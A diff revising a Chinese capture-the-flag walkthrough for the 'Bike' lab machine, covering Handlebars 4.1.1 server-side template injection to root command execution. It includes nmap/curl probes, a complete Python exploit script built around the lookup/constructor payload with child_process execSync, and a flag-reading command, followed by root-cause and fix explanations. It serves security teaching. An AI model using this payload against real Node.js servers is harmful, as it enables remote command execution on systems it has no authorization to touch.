@@ -1,159 +1,175 @@
-# HTB Bike 靶机实战：Handlebars SSTI 如何拿到 root 权限
+# Bike：一个邮件输入框，如何拿到 root Flag？
 
-一个看起来再普通不过的邮件订阅表单，为什么能变成服务器命令执行入口？
+打开 Bike 靶机，眼前只有一个还没正式上线的网站和一个邮箱输入框。没有登录页面，也没有明显的上传功能。我们的目标是从这个简单的入口找到突破口，最终读取目标机器上的 Flag。
 
-Bike 的突破口不在登录页面，也不在 SSH，而在服务端处理邮箱输入的方式：用户输入被放进 Handlebars 模板源码，再交给模板引擎编译。配合旧版 Handlebars 的对象访问行为，攻击者能够从模板表达式走到 Node.js 命令执行。
+本文按实际做题顺序走一遍：**先看开放了什么服务，再尝试网页功能，发现异常后利用漏洞，最后再解释漏洞原理。** 目标地址以 TryToPwn 平台分配的 IP 为准。
 
-本文使用 TryToPwn 的 Bike 重建环境进行分析，先从 Web 表单入手，再结合关键代码解释完整利用链。你也可以在 [TryToPwn](https://trytopwn.com/) 的隔离靶机环境中自行练习。
+## 1. 启动靶机，先看看开放了什么
 
-**环境要点**：HTTP 80/tcp；Node.js、Express 4.18.2、Handlebars 4.1.1。SSH 22/tcp 仅提供可枚举的 banner，并不是本题的登录突破口。
-
-## 1. 访问目标：从邮件表单开始
-
-本题直接提供 HTTP 入口，服务监听在 80/tcp。访问平台提供的地址：
+在 TryToPwn 启动 Bike，等待靶机就绪。打开攻击机终端，把下面的 `<IP>` 替换成靶机 IP。
 
 ```bash
-curl -i http://<TARGET>:80/
+nmap -sV -p- <IP>
 ```
 
-页面显示 Bike 网站仍在建设中，并提供邮件通知表单。提交普通邮箱地址，确认表单的正常行为：
+这一步先回答两个问题：哪些端口开放？分别是什么服务？Bike 当前环境开放 HTTP（80）和 SSH（22）。SSH 虽然存在，但本题的突破口在网页，因此先访问：
+
+```text
+http://<IP>/
+```
+
+页面上有一个邮箱输入框，提示可以留下邮箱，等网站上线后收到通知。
+
+面对这种简单页面，不要急着寻找复杂工具。先正常使用一次：输入 `test@example.com` 并提交。页面会把刚刚输入的邮箱显示出来。现在我们知道，**表单提交的内容会进入服务器的页面生成流程**。
+
+## 2. 试探输入框：服务器会不会把内容当成代码？
+
+先用 `curl` 重放刚才的操作：
 
 ```bash
-curl -i -X POST http://<TARGET>:80/ --data-urlencode 'email=analyst@example.test'
+curl -i -X POST "http://<IP>/" --data-urlencode 'email=test@example.com'
 ```
 
-响应页面会显示提交的邮箱地址。单纯回显输入并不能证明存在 Server-Side Template Injection（SSTI）；需要进一步确认服务端是否把用户输入当作模板源码解析。
-
-## 2. 模板注入探测：先识别引擎
-
-向同一个字段提交模板表达式：
+接下来把邮箱换成一段模板表达式：
 
 ```bash
-curl -i -X POST http://<TARGET>:80/ --data-urlencode 'email={{7*7}}'
+curl -i -X POST "http://<IP>/" --data-urlencode 'email={{7*7}}'
 ```
 
-在当前构建的异常处理逻辑下，非法模板会导致 HTTP 500，并可能在响应中暴露 Handlebars parser/compiler 的异常堆栈。堆栈路径包含 `handlebars/dist/cjs/handlebars/compiler`，因此可以识别服务端使用的模板引擎。
+这里的 `{{7*7}}` 是常见的模板探针，不是要真的注册邮箱。我们关心的是服务器如何处理这串特殊字符。
 
-Handlebars 不支持 Jinja2 风格的算术表达式求值。当前靶机中的 `{{7*7}}` 不会计算并返回 `49`；它会触发模板解析错误。这个错误的价值在于暴露了模板解析器的模块路径，而不是完成了一次乘法运算。
+在 Bike 使用的 Handlebars 模板引擎中，`{{7*7}}` **不会像某些其他模板引擎那样计算出 49**。这段内容可能触发模板解析异常。当前靶机的错误处理代码会将异常堆栈返回给客户端，因此可以留意响应中是否出现 `handlebars`、`compiler` 等字样。
 
-## 3. 漏洞根因：用户输入被编译成模板
+如果你看到了这些信息，说明输入很可能进入了模板编译过程。接下来尝试利用 Handlebars 旧版本的模板注入问题，而不是继续盲猜邮箱格式。
 
-当前实现的核心逻辑位于 `labs/bike/server.js` 的 `render(email)`：
+## 3. 利用漏洞：让服务器执行一条命令
+
+先不要急着读 Flag。最简单的验证方式是让服务器执行：
+
+```bash
+id -un
+```
+
+它只会显示当前执行命令的用户名，适合用来判断我们是否真的获得了命令执行能力。
+
+Bike 的利用载荷比较长，涉及 Handlebars 的 `with`、`lookup` 和函数调用。手动在浏览器输入容易出错。下面用一个 Python 脚本完成发送过程。将代码保存为 `bike.py`：
+
+```python
+import sys
+import html
+import urllib.parse
+import urllib.request
+
+def payload(command):
+    expression = (
+        "process.mainModule.require('child_process').execSync("
+        + repr(command) + ")"
+    )
+    return '''{{{{#with "s" as |string|}}}}
+  {{{{#with "e"}}}}
+    {{{{#with split as |conslist|}}}}
+      {{{{this.pop}}}}
+      {{{{this.push (lookup string.sub "constructor")}}}}
+      {{{{this.pop}}}}
+      {{{{#with string.split as |codelist|}}}}
+        {{{{this.pop}}}}
+        {{{{this.push "return {expression};"}}}}
+        {{{{this.pop}}}}
+        {{{{#each conslist}}}}
+          {{{{#with (string.sub.apply 0 codelist)}}}}
+            {{{{this}}}}
+          {{{{/with}}}}
+        {{{{/each}}}}
+      {{{{/with}}}}
+    {{{{/with}}}}
+  {{{{/with}}}}
+{{{{/with}}}}'''.format(expression=expression)
+
+def run(url, command):
+    data = urllib.parse.urlencode({"email": payload(command)}).encode()
+    req = urllib.request.Request(url.rstrip("/") + "/", data=data, method="POST")
+    try:
+        with urllib.request.urlopen(req, timeout=10) as response:
+            print("HTTP:", response.status)
+            print(html.unescape(response.read().decode("utf-8", "replace")))
+    except urllib.error.HTTPError as error:
+        print("HTTP:", error.code)
+        print(error.read().decode("utf-8", "replace"))
+
+if len(sys.argv) != 2:
+    raise SystemExit("用法: python3 bike.py http://<IP>")
+
+run(sys.argv[1], "id -un")
+```
+
+运行：
+
+```bash
+python3 bike.py http://<IP>
+```
+
+查看响应中的命令输出。如果成功出现 `root`，说明服务器执行了我们的命令，而且执行身份是 root。注意：这里的 `root` 是预期验证结果，不是本文重新运行靶机得到的截图。
+
+如果返回 500，先检查目标地址、请求是否到达 `POST /`、代码是否完整复制，以及目标是否仍使用对应的旧版 Handlebars。
+
+## 4. 读取 Flag
+
+既然已经能执行命令，下一步就是找到题目要求的 Flag。当前 Bike 重建环境将目标文件放在 `/root/flag.txt`。
+
+把脚本最后一行：
+
+```python
+run(sys.argv[1], "id -un")
+```
+
+改成：
+
+```python
+run(sys.argv[1], "cat /root/flag.txt")
+```
+
+再次运行：
+
+```bash
+python3 bike.py http://<IP>
+```
+
+成功时，响应页面会包含命令输出。找到 Flag 后，把它提交到 TryToPwn 对应题目的答案框即可。这里不公开 Flag 的实际值，避免影响练习体验。
+
+至此，我们从一个普通邮箱输入框走到了服务器命令执行，没有通过 SSH 登录，也没有单独的本地提权步骤。
+
+## 5. 回头看：为什么邮箱输入框能执行命令？
+
+现在已经走过攻击流程，再来看原因就容易理解了。
+
+正常情况下，网页模板应该是固定的，用户输入只是填入模板的数据。例如：
 
 ```javascript
-const resultHtml = hasEmail
-  ? \`<p class="result">We will contact you at: \${email}</p>\`
-  : '';
-
-const tpl = \`... \${resultHtml} ...\`;
-return handlebars.compile(tpl)({});
-```
-
-服务端先把用户提交的 `email` 拼接进模板字符串，之后才调用 `handlebars.compile()`。因此，用户输入中的 `{{...}}` 已经处于模板源码内部，会被 Handlebars 当成模板表达式解析。
-
-安全的写法应当让模板源码保持固定，再把用户输入作为数据传给模板：
-
-```javascript
-const tpl = handlebars.compile(
-  '<p class="result">We will contact you at: {{email}}</p>'
+const template = handlebars.compile(
+  "<p>We will contact you at: {{email}}</p>"
 );
-return tpl({ email });
+const html = template({ email: userInput });
 ```
 
-在这种写法中，`email` 是模板上下文的数据，不会重新成为模板源码。HTML 转义不能修复把用户输入提前拼进模板源码的问题，因为输入已经在编译阶段被解释。
+但 Bike 的处理方式相反：它先把用户输入拼接进 HTML 字符串，**然后才调用 `handlebars.compile()`**。这意味着用户输入中的 `{{...}}` 也会被模板引擎当作指令解析。
 
-## 4. 从模板表达式到 JavaScript Function
+这类问题叫 **服务端模板注入（SSTI）**。这里还需要第二个条件：Bike 使用的 Handlebars 4.1.1 存在危险对象访问问题。利用载荷通过 `lookup` 接触到 JavaScript 的 `Function` 构造器，再借助 Node.js 的模块加载能力调用 `child_process`，最终执行系统命令。
 
-当前镜像固定使用 Handlebars 4.1.1。该版本处于 GHSA-q42p-pg8m-cqh6 的受影响范围。Handlebars 4.1.2 的 Release Notes 记录了对通过 `lookup` helper 访问 `constructor` 并导致 RCE 的修复。
+为什么直接拿到了 root？因为当前 Bike 的 Web 服务进程就是以 root 身份启动的。漏洞获得的是 **Web 进程已有的权限**，并不是模板注入自动拥有 root 权限。如果同一个应用以低权限账户运行，命令执行的权限边界也会不同。
 
-JavaScript 中函数也是对象，函数对象具有 `constructor` 属性。访问函数对象的 `constructor` 可以到达 JavaScript 的 `Function` 构造器。该构造器接收字符串形式的函数体，并创建一个新的 JavaScript 函数。
+## 6. 做完这台靶机，应该记住什么？
 
-当前利用链的关键属性访问是：
+Bike 的重点不是背下那一大段 Handlebars payload，而是学会一种排查顺序：
 
-```handlebars
-{{this.push (lookup string.sub "constructor")}}
-```
+1. **先用正常输入理解页面功能。** 只有知道输入如何被处理，才知道往哪里测试。
+2. **再用小探针判断漏洞类型。** 不同模板引擎的语法不一样，不能看到 `{{...}}` 就期待 `49`。
+3. **先用无害命令确认执行能力。** 确认身份与权限，再完成题目目标。
+4. **最后理解根因。** 不可信数据进入模板源码，加上旧版组件的危险对象访问行为，才形成了这条攻击链。
 
-`string.sub` 是字符串方法对应的函数对象；`lookup` helper 按属性名查找它的 `constructor`，取得 JavaScript 的 `Function` 构造器。旧版 Handlebars 对原型链危险属性的访问限制不足，使模板可以触及这条构造器路径。
+从防御角度看，修复应当包括：将用户输入作为模板数据而不是模板源码、升级 Handlebars、避免向用户暴露异常堆栈，以及让 Web 服务以低权限账户运行。
 
-完整 Payload 还组合了 `with`、`each`、`push`、`pop` 和 `apply`。这些 helper 和方法共同整理模板上下文：把 Function 构造器放入迭代上下文，把函数体字符串放入参数列表，再通过 `apply` 在当前上下文中调用构造器。Handlebars 的函数上下文求值行为使构造出的函数能够在模板渲染过程中执行。
-
-这不是 Handlebars 提供了 shell helper，而是模板通过旧版本的原型属性访问和上下文调用行为，把 JavaScript 函数构造能力暴露了出来。单独读取 `constructor` 并不等于完成命令执行；上下文切换和函数调用链同样重要。
-
-## 5. Node.js 模块加载：为什么不能直接调用 require
-
-在动态创建的函数体中直接调用 CommonJS 的 `require`，该类动态函数中直接使用局部模块变量会出现：
-
-```text
-ReferenceError: require is not defined
-```
-
-`require` 并不是 Node.js 的全局变量。在 CommonJS 模块中，它由 Node.js 的模块包装函数作为局部参数提供。
-
-JavaScript 的 `Function` 构造器创建的新函数不会捕获创建位置的词法作用域。因此，新函数不能直接读取原始 CommonJS 模块包装函数中的局部 `require`。
-
-当前 Node.js CommonJS 环境中，可以通过全局的 `process` 对象访问主模块，并使用其模块加载器：
-
-```javascript
-process.mainModule.require('child_process')
-```
-
-`process.mainModule` 在较新的 Node.js 中已经弃用，但在当前重建环境的 Node.js 20 CommonJS 运行时仍可用于这条复现链。通过主模块的 `require`，模板构造出的函数可以加载 Node.js 内置的 `child_process` 模块。
-
-## 6. 命令执行与 Flag
-
-在获得授权的隔离环境中，可从仓库根目录使用随靶机提供的利用脚本：
-
-```bash
-python3 labs/bike/exploit.py --url http://<TARGET>:80
-```
-
-脚本通过 HTTP POST 把 Handlebars 模板发送到公开表单。它先执行 `id -un`，再读取目标 Flag。
-
-如果利用链成功，按当前 Web 进程权限，`id -un` 应返回：
-
-```text
-root
-```
-
-这是因为当前容器启动脚本 `labs/bike/start.sh` 最后直接执行：
-
-```bash
-exec node /root/Backend/server.js
-```
-
-Dockerfile 没有切换到非特权用户，因此 Node.js Web 服务本身以 root 身份运行。SSTI 取得的命令执行权限直接继承 Web 进程的身份；这里没有先取得普通用户再进行 Linux 本地提权的阶段。
-
-利用脚本通过同一条执行链读取 `/root/flag.txt`。将响应中的完整 Flag 提交到题目即可。
-
-## 7. 复盘：漏洞链与修复
-
-本题的影响由两个不同层面共同构成：
-
-1. **应用层 SSTI 根因**：服务端把不可信的 `email` 输入拼接进模板源码，再调用 `Handlebars.compile()`。只升级模板引擎并不能替代修复这个数据/代码边界错误。
-2. **旧版 Handlebars 的危险对象访问**：Handlebars 4.1.1 允许模板利用 `lookup` 和原型链访问构造器，结合 helper 上下文调用行为构造 JavaScript 函数。Handlebars 4.1.2 修复了这条特定 RCE 路径。
-
-合理的修复方式：
-
-- 保持模板源码固定，只将用户输入作为渲染上下文的数据传入。
-- 升级 Handlebars 到包含相关安全修复的版本，不要重新开放危险的原型属性/方法访问选项。
-- 不要把完整异常堆栈返回给客户端；对外返回通用错误，在服务端日志中保留诊断信息。
-- Web 应用不应以 root 身份运行。即使其他漏洞导致命令执行，也应通过独立低权限账户、最小文件权限和必要的进程/网络隔离限制影响。
-- 不要把 Handlebars 当作执行不可信模板的安全沙箱。
-
-## 延伸阅读
-
-- haunter, *HackTheBox — Starting Point — Tier 1 — Linux — Bike*: https://haunter-actual.github.io/posts/HTB-SP-T1-Bike/
-- Hacking by Doing, *Hack The Box — Bike*: https://hackingbydoing.com/blog/hack-the-box-bike/
-- Mahmoud Gamal, *Handlebars template injection and RCE in a Shopify app*: https://mahmoudsec.blogspot.com/2019/04/handlebars-template-injection-and-rce.html
-- HackTricks, *Server-Side Template Injection — Handlebars*: https://book.hacktricks.xyz/pentesting-web/ssti-server-side-template-injection
-- GitHub Advisory Database, *GHSA-q42p-pg8m-cqh6*: https://github.com/advisories/GHSA-q42p-pg8m-cqh6
-- Handlebars, *Release Notes*: https://github.com/handlebars-lang/handlebars.js/blob/master/release-notes.md
-- Handlebars, *Security*: https://handlebarsjs.com/guide/security.html
-- Node.js, *Modules: CommonJS modules*: https://nodejs.org/api/modules.html
-- MDN, *Function constructor*: https://developer.mozilla.org/en-US/docs/Web/JavaScript/Reference/Global_Objects/Function/Function
-
+想亲自走一遍，可以在 [TryToPwn](https://trytopwn.com/) 中启动 Bike 靶机。建议先自己完成前两步，再回来看后面的利用过程。
 
 ---
 
-*说明：文中代码路径、依赖和攻击机制依据 TryToPwn 当前重建源码整理；命令示例供隔离环境复现，本文不把未经重新运行的终端结果冒充新实测。*
+*参考：Handlebars 安全公告 [GHSA-q42p-pg8m-cqh6](https://github.com/advisories/GHSA-q42p-pg8m-cqh6)。本文针对 TryToPwn 的 Bike 重建环境，未将原版 HTB 的环境差异当作已验证事实。*
